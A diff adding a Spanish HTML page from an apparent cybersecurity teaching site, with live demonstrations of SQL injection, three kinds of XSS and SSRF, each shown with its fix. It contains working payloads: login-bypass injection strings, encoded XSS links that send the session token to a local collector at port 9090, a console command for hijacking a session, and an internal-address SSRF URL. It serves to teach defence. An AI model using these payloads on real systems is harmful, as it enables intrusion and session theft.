@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Demostraciones en vivo | Ciberseguridad Aplicada</title>
+  <link rel="stylesheet" href="css/estilos.css">
+</head>
+<body style="--acc: var(--teal)">
+
+<header class="cabecera">
+  <div class="izq">
+    <a class="marca inicio" href="index.html"><svg width="22" height="22" viewBox="0 0 24 24" fill="#242b35" aria-hidden="true"><path d="M12 2 4 5v6c0 5 3.4 8.6 8 11 4.6-2.4 8-6 8-11V5l-8-3z"/></svg></a>
+    <nav class="menu">
+      <a class="tab-nav" href="index.html">Inicio</a>
+      <a class="tab-nav" href="owasp.html">OWASP</a>
+      <a class="tab-nav" href="top10.html">Top 10</a>
+      <a class="tab-nav" href="cia.html">Tríada CID</a>
+      <a class="tab-nav" href="demostraciones.html#login">Acceso</a>
+      <a class="tab-nav" href="demostraciones.html#muro">Muro</a>
+      <a class="tab-nav" href="demostraciones.html#perfil">Perfil</a>
+      <a class="tab-nav" href="atacante.html">Atacante</a>
+      <a class="tab-nav" href="ia.html">IA</a>
+      <a class="tab-nav" href="casos.html">Casos</a>
+      <a class="tab-nav" href="mitos.html">Mitos</a>
+      <a class="tab-nav" href="tecnologias.html">Tecnologías</a>
+    </nav>
+  </div>
+  <div class="sesion" id="sesionGlobal"></div>
+</header>
+
+<header class="cabecera-pagina"><div class="cp-in">
+  <div class="cp-eyebrow">Sección 04</div>
+  <h1>Demostraciones en vivo</h1>
+  <p>Las cuatro vulnerabilidades, en su versión vulnerable y en su versión corregida.
+    Requiere los servidores locales corriendo.</p>
+</div><div class="cp-num">04</div></header>
+
+<!-- Barra de pestañas de las demostraciones. La navegación visible está en el menú principal;
+     esta barra permanece oculta porque app.js usa sus botones para cambiar de panel. -->
+<div class="subbar" style="display:none">
+  <nav class="menu">
+    <button class="tab activa" data-panel="login">Acceso</button>
+    <button class="tab" data-panel="muro">Muro</button>
+    <button class="tab" data-panel="perfil">Perfil</button>
+  </nav>
+</div>
+
+<main>
+  <div class="contenido">
+
+    <section id="panel-login" class="panel tarjeta">
+      <div class="panel-cab">
+        <h2>Acceso <span class="etq">Inyección SQL, A05</span></h2>
+      </div>
+      <div class="panel-cuerpo">
+        <p class="nota" id="login-aviso"></p>
+        <div id="login-form">
+          <label>Usuario <input id="login-usuario" placeholder="admin"></label>
+          <label>Contraseña <input id="login-contra" placeholder="***"></label>
+          <div class="botones">
+            <button class="btn-sec" onclick="rellenarInyeccion()">Rellenar inyección</button>
+            <button class="btn-sec" onclick="rellenarError()">Provocar error SQL</button>
+            <button class="btn-pri" onclick="enviarLogin()">Entrar</button>
+          </div>
+          <div class="resultado" id="login-res"></div>
+        </div>
+
+        <div class="explica explica-vuln" data-modo="vulnerable">
+          <h4>Por qué es vulnerable</h4>
+          <p>La consulta se arma pegando el texto tal cual:
+            <code>... WHERE usuario='" + u + "'</code>. Con <code>admin' #</code> el atacante
+            cierra la comilla y comenta el resto de la consulta, así que entra sin contraseña.
+            Con <code>' OR '1'='1</code> la condición siempre es verdadera.</p>
+          <p>Además, si la consulta falla, el servidor devuelve el error técnico completo: la traza,
+            el nombre de la base y que es MySQL. Esa información le dice al atacante qué motor y qué
+            estructura atacar (manejo inadecuado de errores, A10).</p>
+        </div>
+        <div class="explica explica-seg" data-modo="seguro">
+          <h4>Cómo se mitigó</h4>
+          <p>La consulta usa parámetros (<code>... WHERE usuario = ?</code>): el texto del usuario
+            nunca se mezcla con la instrucción, así que <code>admin' #</code> se trata como un
+            nombre más y no entra.</p>
+          <p>Ante un fallo se muestra un mensaje genérico ("Ocurrió un error. Intenta más tarde.") con un
+            código de referencia, sin traza ni detalles del servidor. El detalle queda solo en el registro
+            del servidor.</p>
+        </div>
+      </div>
+    </section>
+
+    <section id="panel-muro" class="panel oculto tarjeta">
+      <div class="panel-cab">
+        <h2>Muro de comentarios <span class="etq">Scripts, XSS, A05</span></h2>
+      </div>
+      <div class="panel-cuerpo">
+        <div class="buscador-barra" style="display:flex;gap:8px;flex-wrap:wrap;margin-bottom:18px">
+          <input id="buscar-q" placeholder="Buscar comentarios" style="flex:1;min-width:200px">
+          <button class="btn-sec" onclick="rellenarBusqueda()">Insertar ataque, robar sesión</button>
+          <button class="btn-pri" onclick="buscar()">Buscar</button>
+        </div>
+        <p class="nota">Así es un ataque real de XSS reflejado: la víctima no escribe nada, solo abre
+          un enlace que el atacante le mandó, con el código ya metido en la URL (<code>?q=…</code>).
+          El servidor lo refleja en la respuesta y se ejecuta. Estos enlaces abren en otra pestaña.</p>
+        <div class="botones">
+          <a class="btn-sec" href="?q=%3Cimg%20src%3Dx%20onerror%3D%22new%20Image%28%29.src%3D%27http%3A%2F%2Flocalhost%3A9090%2Frecolectar%3Ftoken%3D%27%2BencodeURIComponent%28localStorage.getItem%28%27token%27%29%29%2B%27%26origen%3D%27%2BencodeURIComponent%28location.href%29%22%3E#muro" target="_blank" rel="noopener">Abrir enlace de búsqueda malicioso</a>
+          <a class="btn-sec" href="?q=seguridad#muro" target="_blank" rel="noopener">Abrir enlace de búsqueda normal</a>
+        </div>
+        <div class="resultado" id="buscar-res" style="margin-bottom:18px"></div>
+
+        <p class="nota" id="muro-sesion"></p>
+        <div id="muro-form">
+          <label>Nuevo comentario
+            <textarea id="muro-txt" rows="3" placeholder="Escribe un comentario"></textarea>
+          </label>
+          <div class="botones">
+            <button class="btn-sec" onclick="rellenarPayload('robar')">Insertar ataque, robar sesión</button>
+            <button class="btn-pri" onclick="publicarComentario()">Publicar</button>
+          </div>
+        </div>
+        <div id="muro-lista" style="margin-top:16px"></div>
+        <p class="nota">En modo vulnerable, al abrir el muro el script de un comentario
+          se ejecuta y envía la sesión al atacante (panel en
+          <a href="http://localhost:9090/" target="_blank">localhost:9090</a>). El detalle de los
+          tres tipos de XSS y del robo de sesión está al final de esta página.</p>
+
+        <hr style="margin:22px 0;border:none;border-top:1px solid #eef1f5">
+        <h3 style="margin:0 0 4px">Saludo desde la URL <span class="etq">XSS basado en DOM, A05</span></h3>
+        <p class="nota">Esta parte lee un valor de la propia <b>URL</b> (<code>?saludo=…</code>) con
+          JavaScript del navegador y lo muestra. El servidor <b>nunca</b> ve ese valor: por eso es
+          "basado en DOM". El ataque va en un enlace manipulado que la víctima abre.</p>
+        <div id="saludo-dom" class="resultado"></div>
+        <div class="botones">
+          <a class="btn-sec" href="?saludo=%3Cimg%20src%3Dx%20onerror%3D%22new%20Image().src%3D'http%3A%2F%2Flocalhost%3A9090%2Frecolectar%3Ftoken%3D'%2BencodeURIComponent(localStorage.getItem('token'))%22%3E#muro" target="_blank" rel="noopener">Abrir enlace malicioso de ejemplo</a>
+          <a class="btn-sec" href="?saludo=Ana#muro" target="_blank" rel="noopener">Abrir enlace normal</a>
+        </div>
+
+        <div class="explica explica-vuln" data-modo="vulnerable">
+          <h4>Por qué es vulnerable</h4>
+          <p>El comentario, el término de búsqueda y el saludo de la URL se insertan en la página
+            con <code>innerHTML</code> sin limpiarlos. Si el texto trae <code>&lt;img onerror=…&gt;</code>
+            o <code>&lt;script&gt;</code>, el navegador lo ejecuta como código. Son los tres tipos de XSS:</p>
+          <ul>
+            <li><b>Almacenado:</b> el comentario malicioso queda guardado y se ejecuta en cada
+              persona que abre el muro.</li>
+            <li><b>Reflejado:</b> el término va en la URL; el servidor lo devuelve dentro de la
+              respuesta y se ejecuta.</li>
+            <li><b>Basado en DOM:</b> el saludo va en la URL (<code>?saludo=</code>) y lo inyecta un
+              script del propio navegador. El servidor nunca lo ve.</li>
+          </ul>
+          <p>El script roba el token de <code>localStorage</code> y lo manda al atacante (9090). Para
+            usarlo no hace falta ningún botón: el atacante abre la consola (F12 → Console) y ejecuta
+            <code>localStorage.setItem('token','&lt;token&gt;'); location.reload()</code>, y queda
+            dentro como la víctima, sin contraseña.</p>
+        </div>
+        <div class="explica explica-seg" data-modo="seguro">
+          <h4>Cómo se mitigó</h4>
+          <p>La salida se escapa: en el servidor con escape de HTML y en el navegador con
+            <code>textContent</code>. Así <code>&lt;img onerror=…&gt;</code> se muestra como texto y
+            no se ejecuta, en los tres casos (almacenado, reflejado y DOM).</p>
+          <p>Además el token viaja en una cookie <code>HttpOnly</code>, que JavaScript no puede leer:
+            aunque llegara a correr un script, no podría robar la sesión.</p>
+        </div>
+      </div>
+    </section>
+
+    <section id="panel-perfil" class="panel oculto tarjeta">
+      <div class="panel-cab">
+        <h2>Perfil <span class="etq">Control de acceso, SSRF, A01</span></h2>
+      </div>
+      <div class="panel-cuerpo">
+        <p class="nota" id="perfil-bloqueo"></p>
+        <div id="perfil-form">
+          <div class="perfil-card">
+            <img id="perfil-avatar" class="avatar" alt="foto de perfil"
+                 src="data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='84' height='84'><rect width='84' height='84' fill='%23e0e6ed'/><circle cx='42' cy='33' r='16' fill='%23aab8c6'/><rect x='18' y='54' width='48' height='26' rx='13' fill='%23aab8c6'/></svg>">
+            <div>
+              <div class="perfil-nombre" id="perfil-nombre">Invitado</div>
+              <div class="tenue">Miembro de la demostración</div>
+            </div>
+          </div>
+          <label>Avatar (desde una URL) <input id="perfil-url" value="https://picsum.photos/200"></label>
+          <div class="botones">
+            <button class="btn-sec" onclick="rellenarUrlInterna()">Usar dirección interna</button>
+            <button class="btn-pri" onclick="enviarFoto()">Actualizar foto</button>
+          </div>
+          <p class="nota">La dirección interna apunta al servicio interno (9000).
+            Necesita ese servidor corriendo.</p>
+          <div class="resultado" id="perfil-res"></div>
+        </div>
+
+        <div class="explica explica-vuln" data-modo="vulnerable">
+          <h4>Por qué es vulnerable</h4>
+          <p>El servidor descarga la dirección que pongas en el avatar, sea cual sea. Si la apuntas a
+            un servicio interno (<code>http://localhost:9000/interno/config</code>), el servidor lo
+            trae y expone datos que desde fuera de la red no se ven. Eso es SSRF: usar al servidor
+            como puente hacia su propia red interna.</p>
+        </div>
+        <div class="explica explica-seg" data-modo="seguro">
+          <h4>Cómo se mitigó</h4>
+          <p>Solo se aceptan direcciones de una lista blanca de servidores de imágenes conocidos
+            (<code>images.unsplash.com</code>, <code>picsum.photos</code>, <code>i.imgur.com</code>).
+            Cualquier otra, como la dirección interna, se rechaza antes de descargarla.</p>
+        </div>
+      </div>
+    </section>
+
+
+  </div>
+</main>
+
+<script src="js/sesion.js"></script>
+<script src="js/api.js"></script>
+<script src="js/app.js"></script>
+</body>
+</html>
